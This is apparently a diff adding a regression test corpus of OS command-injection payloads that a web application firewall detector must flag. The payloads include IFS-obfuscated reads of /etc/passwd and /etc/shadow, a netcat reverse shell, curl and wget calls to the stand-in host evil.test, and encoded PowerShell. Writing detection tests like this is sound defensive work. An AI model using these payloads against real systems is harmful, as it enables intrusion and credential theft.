@@ -1,0 +1,26 @@
+# Curated OS command-injection regression corpus (100% must trigger WafFindingKind::SyntacticShell).
+# Blank lines and '#' comments are ignored. Lines starting with '{' run as JSON POST bodies;
+# lines containing raw '&' run as text/plain POST bodies; others run as query parameter values.
+
+# IFS obfuscation & command substitution
+;cat${IFS}/etc/passwd
+$(cat${IFS}/etc/passwd)
+$(id)
+`whoami`
+%24%28cat%24%7BIFS%7D%2Fetc%2Fpasswd%29
+
+# Piped & chained shell primitives
+| nc -e /bin/sh 198.51.100.1 4444
+&& curl http://evil.test
+x %26%26 curl http://evil.test
+x %26%26 /bin/bash -i
+; /bin/sh -c id
+x | cat /etc/shadow
+x; wget http://evil.test/p.sh
+x; cmd.exe /c whoami
+x; powershell -enc ZQBjAGgAbwA=
+x || python3 -c 'import os'
+x; uname -a
+
+# JSON body command injection
+{"cmd":"x && curl http://evil.test"}
